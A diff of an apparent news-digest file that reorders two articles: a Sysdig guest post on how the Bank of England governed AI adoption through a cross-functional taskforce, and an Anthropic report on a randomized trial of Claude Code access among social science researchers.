+The luckiest thing we did was open the taskforce to everyone who was interested. We ended up with data scientists, lawyers, risk managers, auditors, and HR in the same virtual room. The practitioners saw how compliance thought, and compliance saw what the practitioners were trying to build, long before anyone would normally call them in.
 
-Adoption was indeed swift among our survey respondents. In Figure 1, Panel A, we estimate the rate of diffusion among social scientists whose adoption was not due to our experiment. To do this, we combine our two groups of untreated participants: control participants, who started the period with no regular coding agent use, plus early-adopter participants, who started the period as regular coding agent users and were therefore ineligible for randomization in the experiment. In this combination, the nonadopter control group is smaller than it should be (because the treated group has been removed), so we upweight it to account for this.
+I'd love to say that was a lightning-bolt idea of mine (it wasn't), but if I joined a new organization, it's the first thing I'd do.
 
-Combining these two groups shows that regular coding agent use not driven by our experiment rose from 20% in March to 40% by early October. Note that we surveyed research-active academics in the US and Canada and disclosed that we were recruiting for an experiment that included a Claude account. So these numbers are likely higher than they would be in the overall population of quantitative social scientists.
+Now that the tools act on their own…
 
-How did usage develop among the treated participants? Figure 1, Panel B, shows that they started, like the control group, at zero coding agent use, as we included only nonusers in the experiment. During the two months after we gave them free access to Claude Max, their coding agent use rose to 80%. By October, months after their free trial ended, 46% of the treated group were regularly using coding agents. This is nearly double the rate of the control group and suggests that early exposure to coding agents had an impact on researchers’ willingness to pay for coding agents. Thirty-one percent of the treated group paid for a Claude Max plan after their study credits had been exhausted, compared with 14% of the control group. This suggests that, upon random exposure to these tools, researchers found them useful enough to subsequently pay for.
+A policy can tell a person what's allowed, but whether an agent acting in their name listens is another matter. Agents run on someone's credentials and can reach as far as that person can. In Sysdig's research, which covered more than 300 devices at one company, 61% of tool calls ran with no human approval, and 50% of employees using AI agents worked outside engineering.
 
-Early adopters of coding agents skewed toward economists, researchers at top universities, and researchers with typically male names. These differences persisted even as overall adoption rose over time. Figure 2 shows adoption among untreated participants (again, pooling control and early adopters) over time. Use steadily increased among nearly all subgroups we study. Adoption remained highest among economists, rising from 39% to 72%. Adoption among other disciplines grew less. Early-career scholars continued to adopt at a higher rate than tenured faculty. The gaps between participants with typically male and female names and between the top-ranked universities and others also persisted. Rapid diffusion hasn’t closed the gaps that appeared among early adopters.
+As it learns, an agent’s tools, permissions, and behavior can keep changing while it runs, so a one-off approval at launch won’t tell you much six months later. Staying ahead of that means knowing early where each agent came from and who it belongs to.
 
-If these gaps were due to differences in exposure to coding agents, then our experimental treatment should have erased them. Figure 3 compares treated and control groups at six months. Gaps in coding agent use between disciplines narrowed somewhat in the treated group, particularly between economics and sociology, but meaningful gaps persisted—and in some cases increased. For example, six months after receiving Claude access, 66% of researchers at top-25 institutions were using a coding agent, compared with 41% outside of the top 25. These rates were 30% and 24%, respectively, in the control group. Together, these results suggest that differences in exposure to coding agents were not the main reason for gaps in uptake across groups; the same groups that adopted more rapidly outside the experiment were also more likely to continue their use after trying coding agents.
+Security can't do that alone. It depends on colleagues coming to find you early, and they'll only do that if they see you as someone worth talking to.
 
-Changing the craft of research
+Start with your relationships
 
-What do researchers use coding agents for? Figure 4 shows that participants rarely used AI for ideation or theory generation. Instead, their use was concentrated in data cleaning, analysis, robustness checks, writing, and revising. Early adopters used AI for such tasks around twice as much across the board as the control group. Among early adopters, around two-thirds used AI for data cleaning, analysis, and robustness checks. This is consistent with patterns of Claude use observed across disciplines.
+When someone is about to sign with a big SaaS vendor, do they come and ask what agent access it brings with it? If not, I'd look first at the relationships with your peers.
 
-Did the researchers given Claude Code start using AI the way early adopters did? For the most part, no. In the early stages of research, from ideation to data collection, there was no difference between treated and control participants. Treated researchers continued to come up with their own ideas and design their own studies mostly without AI.
+It's easy for a leadership team to settle into everyone doing their bit and handing over to the next person. Security owns the guardrails, someone else owns the applications, and so on. Agents don’t respect those lines. One might be built by one team, run on another person’s credentials, and reach into systems a third team owns, so nobody sees the whole picture.
 
-Their AI use did increase in some later stages of the research process: data cleaning; analysis and coding; robustness checks; and revising. Compared with the control group, treated participants were 40% more likely to use AI for data cleaning (34% vs. 25%), 20% more likely for analysis (42% vs. 35%), and 40% more likely for running robustness checks (39% vs. 28%). Free Claude accounts changed researchers’ work, particularly in the empirical core of implementing and reporting on research. However, treatment didn’t push researchers into the use patterns of early adopters. Indeed, it is possible that the CLI and coding agent interface actually narrowed treated researchers’ use of agentic AI to focus on coding, analysis, and data cleaning. Overall, treated participants used AI more similarly to the control group than to the early adopters.
+That’s what the taskforce gave us. With everyone in the same room, problems came up early, while they were still easy to fix. It also changed how people saw IT and security: less as the people who reset your password, more as people worth talking to before you buy something.
 
-More and better research?
+My guess is that's not what most security leaders expect to hear, but those relationships are where I'd start.
 
-To see whether access to Claude Code made researchers more productive, we asked them in the six-month survey how many papers they had started in the previous six months and how many they had posted publicly or submitted to a journal. Treated participants started 14% more empirical projects than control participants, but they didn’t submit or post significantly more papers (Figure 5A). These estimates all control for baseline characteristics and baseline output for both treated and control groups. The experiment also allowed only six months for treated participants to complete papers accelerated by coding agents. So it’s possible that these researchers will submit or post more papers in later periods.
-
-We also compared output between early adopters and the control group. Early adopters both started more empirical projects and submitted or posted more papers. The contrast in output between early adopters and treated researchers suggests that early adopters selected positively into coding agent use. However, in these comparisons we control for early adopters’ baseline productivity (their output in the six months prior to the initial survey, mostly before they had started using coding agents themselves). So early adopters not only submitted or posted more papers than the control group, but also became more productive relative to that group. Note also that in our baseline survey, early adopters were starting more projects, but not yet submitting more papers.
-
-Are coding agent users churning out more low-quality projects, as one journal’s study of AI-assisted writing suggests? In each survey, we asked participants to share a recent draft or working paper with us to assess whether coding agents affected the quality of research. An automated grader (Claude Opus 5.5) assessed both the quality of papers and the effort they would have taken without an LLM. For quality, we instructed the grader to rate papers on six dimensions and took their mean: the importance of the contribution, theoretical grounding, research design, data, the execution and robustness of the analysis, and the alignment of claims with evidence. For paper effort, we asked the grader to judge how much effort a competent team using pre-2023 tools would have needed to produce the paper, relative to published empirical papers in the same discipline. These are difficult concepts to measure, and our methods clearly can’t capture some dimensions of quality. But the measures strongly predict correlates of quality and effort.2 When we validated the measures, the quality score predicted journal placement, department status, and career stage. Quality was lowest for PhD students and peaked mid-career. The effort measure increased with the number of coauthors and research assistants, the number of tables and figures, and the existence of replication packages.
-
-At six months, early adopters’ papers scored higher than the control group’s on both quality and effort, after accounting for their baseline paper scores. Treated participants, in contrast, produced papers that scored no better or worse than the control group’s, suggesting that Claude Code access didn’t substantially raise the quality or effort of the research they pursued.
-
-One possible explanation for this result is that social science research isn’t constrained only by code but by other inputs into the process like developing ideas, designing research, and collecting data. To assess this, we asked participants which areas of research were a major constraint on producing more and better research—specifically, “How much does each of the following currently limit the quantity and quality of research you produce?” Figure 7 plots non-coding agent users’ responses to those questions against how much more the treated participants and early adopters used AI for each step in the research process.
-
-As Figure 4 showed, few researchers in the treated or control groups used AI to come up with ideas. But coming up with ideas wasn’t a commonly reported bottleneck. About a third of control participants called data cleaning and coding a moderate or major constraint, and both treated participants and early adopters used AI substantially more for that task. However, some of the most common bottlenecks were finding and accessing suitable data and actually writing the paper. For these tasks, treated participants looked quite similar to controls in their AI use, while early adopters reported substantially more AI use.
-
-These patterns suggest that access to coding agents to accelerate coding and analysis may be insufficient to improve social science output. But patterns of use among early adopters suggest that more thoroughly molding a research workflow around AI, like using coding agents to categorize a substantial corpus of qualitative text or consolidate new public data, could deliver stronger gains.
-
-Researchers’ views of the implications of AI
-
-How did exposure to coding agents change researchers’ views of AI? We asked a suite of questions about what researchers predicted for the future. We didn’t preregister most of these questions, so we treat the results as exploratory.
-
-Early adopters were more optimistic that AI would make social science better and make social scientists more productive (Figure 8). Treated participants were more optimistic than controls, on average, although the difference was small and marginally significant. Still, these patterns suggest that coding agent use is associated with greater positivity about AI’s future impact.
-
-We also asked whether participants expected AI to be as good as the best researchers by 2030 for a variety of tasks. Researchers overwhelmingly expected AI to match the best humans in data analysis (89%), data gathering (73%), and writing (70%). Fewer expected AI capabilities to match humans in the full research cycle (36%) or in deriving breakthrough findings (29%). Early adopters were more optimistic across the areas we asked about; there was very little difference between treated and control groups. Taken together, the findings suggest that random exposure to coding agents—and by extension, use of AI—didn’t change researchers’ expectations of AI’s capabilities.
-
-What other changes do researchers expect, for both collaborations in the field and the institutions through which they work? We predicted that exposure to coding agents would reduce researchers’ interest in collaborative research, but we found little difference between the control and treated groups on whether they said they were likely to coauthor their next research project.
-
-Finally, we asked researchers how they expected AI to reshape their field as a whole. Most respondents expected that by 2030, AI would be used extensively in review and publication. They also anticipated that an increase in the volume of published research would fracture scholarly communities. However, across these predictions, there were few differences by coding agent exposure.
-
-Small differences did emerge when we asked about employment, promotion, and training. Treated participants were somewhat less likely to expect labor-replacing institutional changes, such as layoffs of tenured faculty and dropping coding and statistics classes from doctoral programs. Perhaps experience with prompting coding agents showed researchers that human input remained valuable for research output.
-
-Together, these results provide mixed evidence on how exposure to coding agents affects how researchers view AI and think about the future. Researchers with ambitious expectations about the trajectory of AI capabilities selected into early adoption of coding agents. But exposure to coding agents, at least in this sample, did little to change researchers’ views relative to controls.
-
-Discussion
-
-This study evaluates the effect of coding agents on social scientists’ research productivity. Early adoption of coding agents was associated with increased research output, and this research scored higher on an LLM-based quality measure. Randomly assigning access to coding agents increased AI use and the number of projects started, but it didn’t increase the number of papers posted or submitted to journals over the course of six months, and it had no detectable impact on research quality compared with controls. Treated participants primarily increased AI use to do coding and robustness checks, without pointing it toward other bottlenecks such as finding and accessing data.
-
-Our findings suggest both challenges and potential for AI tools in accelerating science. To our knowledge, this is the first randomized controlled trial of sustained AI coding agent access on scientific output, so it could be informative for future work in other disciplines as well. The treatment amounted to a relatively small subscription fee ($200 for the two months) that changed researchers’ AI use and allowed them to initiate more research. But realizing the full potential of these tools likely requires substantial changes in scientific workflow, rather than automating individual coding tasks.
-
-This study also provides a rare evaluation of the impact of AI coding agents on productivity in knowledge work other than software engineering. It showed that researchers randomly receiving AI access mainly used it to accelerate coding and analysis, but didn’t otherwise substantially change how they worked. In contrast, early adopters of coding agents applied AI across a wider range of tasks. The workflows of these early adopters suggest that for coding agents to accelerate work other than software engineering, they may require broad and creative application to noncoding tasks.
-
-References
-
-Brodeur, Abel, David Valenta, Alexandru Marcoci, et al. 2026. “AI-Assisted Teams Outperform AI-Led Teams but Not Human-Only Teams in Assessing Research Reproducibility in Quantitative Social Science.” PNAS 123 (22): e2524747123. https://doi.org/10.1073/pnas.2524747123
-
-Gartenberg, Claudine, Sharique Hasan, Alex Murray, and Lamar Pierce. 2026. “More Versus Better: Artificial Intelligence, Incentives, and the Emerging Crisis in Peer Review.” Organization Science 37 (3). https://doi.org/10.1287/orsc.2026.ed.v37.n3
-
-Hermle, Johannes, Benjamin Jones, Lukas Althoff, Ryan Heller, Thomas Lyttelton, Carolyn Stein, Nathan Wilmers, Maxim Massenkoff, and Peter McCrory. 2026. “AI for Scientific Discovery: How Researchers Use Claude.” Anthropic. https://www.anthropic.com/research/how-researchers-use-claude
-
-Lyttelton, Thomas, Maxim Massenkoff, and Nathan Wilmers. 2026. “Coding Agents in the Social Sciences.” Anthropic. https://www.anthropic.com/research/coding-agents-social-sciences
-
-Nature Index. 2025. “2025 Research Leaders: Leading Institutions.” Nature. https://www.nature.com/nature-index/research-leaders/2025/institution/all/all/global
-
-Wang, Binglu, Weixin Liang, Jiahui Xue, Yuhui Zhang, Hancheng Cao, Dashun Wang, and Yian Yin. 2026. “Human-AI Collaboration in Science at Scale: A Global Large-Scale Randomized Field Experiment.” arXiv:2605.24180. https://arxiv.org/abs/2605.24180
+I'll be telling the rest of the taskforce story in the opening keynote at Ground Truth: London on December 9. If that question is on your mind, come and join us.
 
 ### [How Anthropic's engineers turn ideas into AI agents](https://claude.com/resources/articles/how-anthropics-engineers-turn-ideas-into-ai-agents)
 2026-12-07 · Claude Blog · Anthropic
@@ -13601,58 +14872,108 @@ Acknowledgements
 
 Written by Abby Sticha, with contributions from Giorgio Demarchi, Alex Paris, Garvan Doyle, Joe Sweeny, Alena Fedorenko, and the rest of Anthropic's FDE team.
 
-### [Who owns the AI already running in your organization?](https://webflow.sysdig.com/blog/who-owns-the-ai-already-running-in-your-organization)
-2026-12-07 · Falco / Sysdig Blog · Falco / Sysdig
+### [Can coding agents accelerate social science?](https://www.anthropic.com/research/social-science-rct)
+2026-12-07 · Anthropic Research
 
-> None of those groups could be brought along by IT alone, and that's the lesson I keep coming back to: AI only lands safely when people across the business feel they own it
+> In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity
 
-This post is written by guest author Will Lovell, former Head of Future Technology at the Bank of England, who will be participating with us in the Ground Truth London event on AI workload security.
+Download the PDF.
 
-When we rolled out AI at the Bank of England, I realised that the organization split into three groups. Roughly 80% of people wanted the tools, but they also wanted to know what they could and couldn't do. About 10% wanted to keep moving fast outside the guardrails. The other 10% were worried for all sorts of reasons. While these numbers are a rough approximation, most anyone who has run an AI program will recognize the shape.
+Over the last year, researchers have rapidly adopted coding agents. In March 2026, we launched a randomized controlled trial to study how these coding agents affect social science researchers’ productivity. We recruited researchers who hadn’t yet adopted coding agents and randomly gave 400 of them access to Claude Code. We then surveyed them and a control group over the following six months. We also followed around 250 researchers who had already adopted coding agents.
 
-None of those groups could be brought along by IT alone, and that's the lesson I keep coming back to: AI only lands safely when people across the business feel they own it.
+We found:
 
-It started when ChatGPT arrived. The Bank was already using AI for a small number of specific jobs. Suddenly it was everywhere, and by mid-2023 the Governor brought a group of us together and asked what we were doing about it. We didn't have an answer, so we set up a taskforce, and I ended up chairing it.
+Regular coding agent use among the quantitative social scientists we surveyed increased from 20% in March 2026 to 40% in October 2026. Researchers who had already voluntarily adopted coding agents by the baseline survey produced more research than nonadopters. An automated LLM grader scored their work higher on quality.
 
-Looking back, what we did falls into three piles: what we planned, what we had to react to, and where we got lucky. All three came down to getting the rest of the Bank to own AI with us.
+Researchers randomly given two months of Claude Code were more likely than the control group to use AI for data cleaning (34% vs. 25%), analysis (42% vs. 35%), and robustness checks (39% vs. 28%). After their free months ended, 31% paid for Claude Max, compared with 14% of the control group.
 
-What we planned
+Researchers who received Claude Code started 14% more empirical research projects than the control group but—unlike early adopters—hadn’t submitted or posted more papers after six months. Our automated grader scored their work on par with the control group.
 
-In a high compliance organization like the Bank, a lot of people won't do something if they aren't sure they're allowed to. So we needed a written policy, and we made a deliberate choice about its tone. Most policies read as a list of "thou shalt nots." Our approach was to make it empowering by simply saying “if you meet these criteria, go ahead and use AI.”
+These null results on research quality and papers submitted or posted could reflect the limited range of research tasks the treated researchers applied coding agents to. Participants reported that data availability and writing, rather than coding and data management, were the key barriers to producing more and better research.
 
-We also chose not to write a separate rulebook. The Bank already had policies for information security, privacy, and third-party risk, and nobody needed a long list of AI exceptions. So we lined it up with what existed instead.
+Introduction
 
-What we had to react to
+Ambitious promises of AI benefits often hinge on whether AI can accelerate scientific discovery. Some parts of discovery are hard to speed up, like monitoring participants in a vaccine trial or waiting for responses to a survey. But much of science depends on careful data analysis. As quantitative social scientists, we spent substantial time wrestling with programming syntax to clean data, run regressions, and tweak charts—until a year ago. When we tried coding agents for the first time, we realized that much of this work could be automated. Beyond summarizing and drawing connections across existing research, as chatbots could do, coding agents could analyze data and produce new results.
 
-We ran more communications campaigns than I can remember and still found people who hadn't heard there was a policy. It took time to explain that something like Claude Code was not on the allow list, in spite of it being a reputable product, because we couldn’t get a guarantee on where the data goes. What I learned is that you just have to keep going, and accept that some people are so heads-down the comms will pass them by.
+At the time, many of our colleagues hadn’t yet tried these new tools. We saw an opportunity to study, in real time, changes in how science gets done. In March 2026, we launched a randomized controlled trial in which we randomly assigned access to Claude Code (via two months of a free Claude Max account) to a subset of participants. Two coauthors (Wilmers and Lyttelton) started this investigation as an MIT research project, and the other author (Massenkoff) helped initiate a collaboration in which Anthropic provided accounts and tokens for research. We recruited participants over email, targeting quantitative social scientists actively engaged in research. In total, 1,208 respondents qualified for the study. Of these, 248 were already using coding agents; we excluded these early adopters from random assignment but included them in follow-up surveys. Of the remaining 960, we randomly assigned 400 to receive Claude Code and 560 to a control group. In May, we reported the findings of the baseline survey and described the initial sample in detail.
 
-Shadow AI forced our biggest change of mindset. We started out blocking URLs, but the big models turned up in so many sites that we soon gave up on whack-a-mole. We told people which tools were prohibited and why (we had to explain more than once why Qwen was on that list), and that a breach could ultimately be a disciplinary matter. We treated them like adults: here's the rule, here's why, and here's what happens if you break it. People started coming forward on their own, detailing the tools that they were using.
+Here, we present the results of the trial, asking how access to Claude Code changed participants’ research over the six months. To our knowledge, this is the first randomized evaluation of how sustained access to an AI tool affects researchers’ ongoing work.1 We preregistered our outcomes and model specifications. Our full analysis and write-up of the study is here.
 
-Where we got lucky
+Who is adopting coding agents, and how quickly?
 
-The luckiest thing we did was open the taskforce to everyone who was interested. We ended up with data scientists, lawyers, risk managers, auditors, and HR in the same virtual room. The practitioners saw how compliance thought, and compliance saw what the practitioners were trying to build, long before anyone would normally call them in.
+We launched this experiment because we anticipated that researchers would rapidly adopt coding agents. By coding agents, we mean LLMs with an agentic harness like Claude Code or OpenAI’s Codex that allows them to run code and perform computer commands. When we planned the study, coding agents were accessed exclusively through command-line interfaces (CLIs) and were the only agentic harnesses widely accessible to academics. Coding agents were designed to write computer code and support software engineering, but can be used for a range of tasks beyond coding, as we discuss below.
 
-I'd love to say that was a lightning-bolt idea of mine (it wasn't), but if I joined a new organization, it's the first thing I'd do.
+Adoption was indeed swift among our survey respondents. In Figure 1, Panel A, we estimate the rate of diffusion among social scientists whose adoption was not due to our experiment. To do this, we combine our two groups of untreated participants: control participants, who started the period with no regular coding agent use, plus early-adopter participants, who started the period as regular coding agent users and were therefore ineligible for randomization in the experiment. In this combination, the nonadopter control group is smaller than it should be (because the treated group has been removed), so we upweight it to account for this.
 
-Now that the tools act on their own…
+Combining these two groups shows that regular coding agent use not driven by our experiment rose from 20% in March to 40% by early October. Note that we surveyed research-active academics in the US and Canada and disclosed that we were recruiting for an experiment that included a Claude account. So these numbers are likely higher than they would be in the overall population of quantitative social scientists.
 
-A policy can tell a person what's allowed, but whether an agent acting in their name listens is another matter. Agents run on someone's credentials and can reach as far as that person can. In Sysdig's research, which covered more than 300 devices at one company, 61% of tool calls ran with no human approval, and 50% of employees using AI agents worked outside engineering.
+How did usage develop among the treated participants? Figure 1, Panel B, shows that they started, like the control group, at zero coding agent use, as we included only nonusers in the experiment. During the two months after we gave them free access to Claude Max, their coding agent use rose to 80%. By October, months after their free trial ended, 46% of the treated group were regularly using coding agents. This is nearly double the rate of the control group and suggests that early exposure to coding agents had an impact on researchers’ willingness to pay for coding agents. Thirty-one percent of the treated group paid for a Claude Max plan after their study credits had been exhausted, compared with 14% of the control group. This suggests that, upon random exposure to these tools, researchers found them useful enough to subsequently pay for.
 
-As it learns, an agent’s tools, permissions, and behavior can keep changing while it runs, so a one-off approval at launch won’t tell you much six months later. Staying ahead of that means knowing early where each agent came from and who it belongs to.
+Early adopters of coding agents skewed toward economists, researchers at top universities, and researchers with typically male names. These differences persisted even as overall adoption rose over time. Figure 2 shows adoption among untreated participants (again, pooling control and early adopters) over time. Use steadily increased among nearly all subgroups we study. Adoption remained highest among economists, rising from 39% to 72%. Adoption among other disciplines grew less. Early-career scholars continued to adopt at a higher rate than tenured faculty. The gaps between participants with typically male and female names and between the top-ranked universities and others also persisted. Rapid diffusion hasn’t closed the gaps that appeared among early adopters.
 
-Security can't do that alone. It depends on colleagues coming to find you early, and they'll only do that if they see you as someone worth talking to.
+If these gaps were due to differences in exposure to coding agents, then our experimental treatment should have erased them. Figure 3 compares treated and control groups at six months. Gaps in coding agent use between disciplines narrowed somewhat in the treated group, particularly between economics and sociology, but meaningful gaps persisted—and in some cases increased. For example, six months after receiving Claude access, 66% of researchers at top-25 institutions were using a coding agent, compared with 41% outside of the top 25. These rates were 30% and 24%, respectively, in the control group. Together, these results suggest that differences in exposure to coding agents were not the main reason for gaps in uptake across groups; the same groups that adopted more rapidly outside the experiment were also more likely to continue their use after trying coding agents.
 
-Start with your relationships
+Changing the craft of research
 
-When someone is about to sign with a big SaaS vendor, do they come and ask what agent access it brings with it? If not, I'd look first at the relationships with your peers.
+What do researchers use coding agents for? Figure 4 shows that participants rarely used AI for ideation or theory generation. Instead, their use was concentrated in data cleaning, analysis, robustness checks, writing, and revising. Early adopters used AI for such tasks around twice as much across the board as the control group. Among early adopters, around two-thirds used AI for data cleaning, analysis, and robustness checks. This is consistent with patterns of Claude use observed across disciplines.
 
-It's easy for a leadership team to settle into everyone doing their bit and handing over to the next person. Security owns the guardrails, someone else owns the applications, and so on. Agents don’t respect those lines. One might be built by one team, run on another person’s credentials, and reach into systems a third team owns, so nobody sees the whole picture.
+Did the researchers given Claude Code start using AI the way early adopters did? For the most part, no. In the early stages of research, from ideation to data collection, there was no difference between treated and control participants. Treated researchers continued to come up with their own ideas and design their own studies mostly without AI.
 
-That’s what the taskforce gave us. With everyone in the same room, problems came up early, while they were still easy to fix. It also changed how people saw IT and security: less as the people who reset your password, more as people worth talking to before you buy something.
+Their AI use did increase in some later stages of the research process: data cleaning; analysis and coding; robustness checks; and revising. Compared with the control group, treated participants were 40% more likely to use AI for data cleaning (34% vs. 25%), 20% more likely for analysis (42% vs. 35%), and 40% more likely for running robustness checks (39% vs. 28%). Free Claude accounts changed researchers’ work, particularly in the empirical core of implementing and reporting on research. However, treatment didn’t push researchers into the use patterns of early adopters. Indeed, it is possible that the CLI and coding agent interface actually narrowed treated researchers’ use of agentic AI to focus on coding, analysis, and data cleaning. Overall, treated participants used AI more similarly to the control group than to the early adopters.
 
-My guess is that's not what most security leaders expect to hear, but those relationships are where I'd start.
+More and better research?
 
-I'll be telling the rest of the taskforce story in the opening keynote at Ground Truth: London on December 9. If that question is on your mind, come and join us.
+To see whether access to Claude Code made researchers more productive, we asked them in the six-month survey how many papers they had started in the previous six months and how many they had posted publicly or submitted to a journal. Treated participants started 14% more empirical projects than control participants, but they didn’t submit or post significantly more papers (Figure 5A). These estimates all control for baseline characteristics and baseline output for both treated and control groups. The experiment also allowed only six months for treated participants to complete papers accelerated by coding agents. So it’s possible that these researchers will submit or post more papers in later periods.
+
+We also compared output between early adopters and the control group. Early adopters both started more empirical projects and submitted or posted more papers. The contrast in output between early adopters and treated researchers suggests that early adopters selected positively into coding agent use. However, in these comparisons we control for early adopters’ baseline productivity (their output in the six months prior to the initial survey, mostly before they had started using coding agents themselves). So early adopters not only submitted or posted more papers than the control group, but also became more productive relative to that group. Note also that in our baseline survey, early adopters were starting more projects, but not yet submitting more papers.
+
+Are coding agent users churning out more low-quality projects, as one journal’s study of AI-assisted writing suggests? In each survey, we asked participants to share a recent draft or working paper with us to assess whether coding agents affected the quality of research. An automated grader (Claude Opus 5.5) assessed both the quality of papers and the effort they would have taken without an LLM. For quality, we instructed the grader to rate papers on six dimensions and took their mean: the importance of the contribution, theoretical grounding, research design, data, the execution and robustness of the analysis, and the alignment of claims with evidence. For paper effort, we asked the grader to judge how much effort a competent team using pre-2023 tools would have needed to produce the paper, relative to published empirical papers in the same discipline. These are difficult concepts to measure, and our methods clearly can’t capture some dimensions of quality. But the measures strongly predict correlates of quality and effort.2 When we validated the measures, the quality score predicted journal placement, department status, and career stage. Quality was lowest for PhD students and peaked mid-career. The effort measure increased with the number of coauthors and research assistants, the number of tables and figures, and the existence of replication packages.
+
+At six months, early adopters’ papers scored higher than the control group’s on both quality and effort, after accounting for their baseline paper scores. Treated participants, in contrast, produced papers that scored no better or worse than the control group’s, suggesting that Claude Code access didn’t substantially raise the quality or effort of the research they pursued.
+
+One possible explanation for this result is that social science research isn’t constrained only by code but by other inputs into the process like developing ideas, designing research, and collecting data. To assess this, we asked participants which areas of research were a major constraint on producing more and better research—specifically, “How much does each of the following currently limit the quantity and quality of research you produce?” Figure 7 plots non-coding agent users’ responses to those questions against how much more the treated participants and early adopters used AI for each step in the research process.
+
+As Figure 4 showed, few researchers in the treated or control groups used AI to come up with ideas. But coming up with ideas wasn’t a commonly reported bottleneck. About a third of control participants called data cleaning and coding a moderate or major constraint, and both treated participants and early adopters used AI substantially more for that task. However, some of the most common bottlenecks were finding and accessing suitable data and actually writing the paper. For these tasks, treated participants looked quite similar to controls in their AI use, while early adopters reported substantially more AI use.
+
+These patterns suggest that access to coding agents to accelerate coding and analysis may be insufficient to improve social science output. But patterns of use among early adopters suggest that more thoroughly molding a research workflow around AI, like using coding agents to categorize a substantial corpus of qualitative text or consolidate new public data, could deliver stronger gains.
+
+Researchers’ views of the implications of AI
+
+How did exposure to coding agents change researchers’ views of AI? We asked a suite of questions about what researchers predicted for the future. We didn’t preregister most of these questions, so we treat the results as exploratory.
+
+Early adopters were more optimistic that AI would make social science better and make social scientists more productive (Figure 8). Treated participants were more optimistic than controls, on average, although the difference was small and marginally significant. Still, these patterns suggest that coding agent use is associated with greater positivity about AI’s future impact.
+
+We also asked whether participants expected AI to be as good as the best researchers by 2030 for a variety of tasks. Researchers overwhelmingly expected AI to match the best humans in data analysis (89%), data gathering (73%), and writing (70%). Fewer expected AI capabilities to match humans in the full research cycle (36%) or in deriving breakthrough findings (29%). Early adopters were more optimistic across the areas we asked about; there was very little difference between treated and control groups. Taken together, the findings suggest that random exposure to coding agents—and by extension, use of AI—didn’t change researchers’ expectations of AI’s capabilities.
+
+What other changes do researchers expect, for both collaborations in the field and the institutions through which they work? We predicted that exposure to coding agents would reduce researchers’ interest in collaborative research, but we found little difference between the control and treated groups on whether they said they were likely to coauthor their next research project.
+
+Finally, we asked researchers how they expected AI to reshape their field as a whole. Most respondents expected that by 2030, AI would be used extensively in review and publication. They also anticipated that an increase in the volume of published research would fracture scholarly communities. However, across these predictions, there were few differences by coding agent exposure.
+
+Small differences did emerge when we asked about employment, promotion, and training. Treated participants were somewhat less likely to expect labor-replacing institutional changes, such as layoffs of tenured faculty and dropping coding and statistics classes from doctoral programs. Perhaps experience with prompting coding agents showed researchers that human input remained valuable for research output.
+
+Together, these results provide mixed evidence on how exposure to coding agents affects how researchers view AI and think about the future. Researchers with ambitious expectations about the trajectory of AI capabilities selected into early adoption of coding agents. But exposure to coding agents, at least in this sample, did little to change researchers’ views relative to controls.
+
+Discussion
+
+This study evaluates the effect of coding agents on social scientists’ research productivity. Early adoption of coding agents was associated with increased research output, and this research scored higher on an LLM-based quality measure. Randomly assigning access to coding agents increased AI use and the number of projects started, but it didn’t increase the number of papers posted or submitted to journals over the course of six months, and it had no detectable impact on research quality compared with controls. Treated participants primarily increased AI use to do coding and robustness checks, without pointing it toward other bottlenecks such as finding and accessing data.
+
+Our findings suggest both challenges and potential for AI tools in accelerating science. To our knowledge, this is the first randomized controlled trial of sustained AI coding agent access on scientific output, so it could be informative for future work in other disciplines as well. The treatment amounted to a relatively small subscription fee ($200 for the two months) that changed researchers’ AI use and allowed them to initiate more research. But realizing the full potential of these tools likely requires substantial changes in scientific workflow, rather than automating individual coding tasks.
+
+This study also provides a rare evaluation of the impact of AI coding agents on productivity in knowledge work other than software engineering. It showed that researchers randomly receiving AI access mainly used it to accelerate coding and analysis, but didn’t otherwise substantially change how they worked. In contrast, early adopters of coding agents applied AI across a wider range of tasks. The workflows of these early adopters suggest that for coding agents to accelerate work other than software engineering, they may require broad and creative application to noncoding tasks.
+
+References
+
+Brodeur, Abel, David Valenta, Alexandru Marcoci, et al. 2026. “AI-Assisted Teams Outperform AI-Led Teams but Not Human-Only Teams in Assessing Research Reproducibility in Quantitative Social Science.” PNAS 123 (22): e2524747123. https://doi.org/10.1073/pnas.2524747123
+
+Gartenberg, Claudine, Sharique Hasan, Alex Murray, and Lamar Pierce. 2026. “More Versus Better: Artificial Intelligence, Incentives, and the Emerging Crisis in Peer Review.” Organization Science 37 (3). https://doi.org/10.1287/orsc.2026.ed.v37.n3
+
+Hermle, Johannes, Benjamin Jones, Lukas Althoff, Ryan Heller, Thomas Lyttelton, Carolyn Stein, Nathan Wilmers, Maxim Massenkoff, and Peter McCrory. 2026. “AI for Scientific Discovery: How Researchers Use Claude.” Anthropic. https://www.anthropic.com/research/how-researchers-use-claude
+
+Lyttelton, Thomas, Maxim Massenkoff, and Nathan Wilmers. 2026. “Coding Agents in the Social Sciences.” Anthropic. https://www.anthropic.com/research/coding-agents-social-sciences
+
+Nature Index. 2025. “2025 Research Leaders: Leading Institutions.” Nature. https://www.nature.com/nature-index/research-leaders/2025/institution/all/all/global
+
+Wang, Binglu, Weixin Liang, Jiahui Xue, Yuhui Zhang, Hancheng Cao, Dashun Wang, and Yian Yin. 2026. “Human-AI Collaboration in Science at Scale: A Global Large-Scale Randomized Field Experiment.” arXiv:2605.24180. https://arxiv.org/abs/2605.24180
 
 ### [Governing Cryptographic Risk with CBOMs in the Software System of Record](https://jfrog.com/blog/governing-cryptographic-risk-with-cboms-in-the-software-system-of-record/)
 2026-12-06 · JFrog Blog
@@ -14633,9 +15954,6 @@ And if you want to see what defending forward looks like in practice, watch our 
 
 That's the kind of partnership we hope to keep building through Resilient SI.
 
-### [Booz Allen CEO Horacio Rozanski: AI and quantum raise cyber risk](https://news.google.com/rss/articles/CBMiqgFBVV95cUxOUVI5MHRGX1gzc1hLLUFtdVA2Si1vdk5DaHB6MEpBc2Y3VGhuNGIwUTFhZzNFYVplT2Ita2h3TnJHTTJBZ1otVTFZSFEtUmZGb0lZNGtwdVB3c01nNVBSZ0hSOEtkWGZmWEJ0cEQzUHdjVEplMFdOU2xneXozcWpMNlBIZUVJam4xZ2hnb0pxSDdfcnY1MmUwemkwNE5KZzFrTUIzWWZoaVYtdw?oc=5)
-2026-12-04 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
 ### [Post-quantum and AI-resistant smartcard authentication: A four-step path for cybersecurity readiness](https://www.silverfort.com/blog/post-quantum-smartcard-authentication/)
 2026-12-04 · Silverfort Blog
 
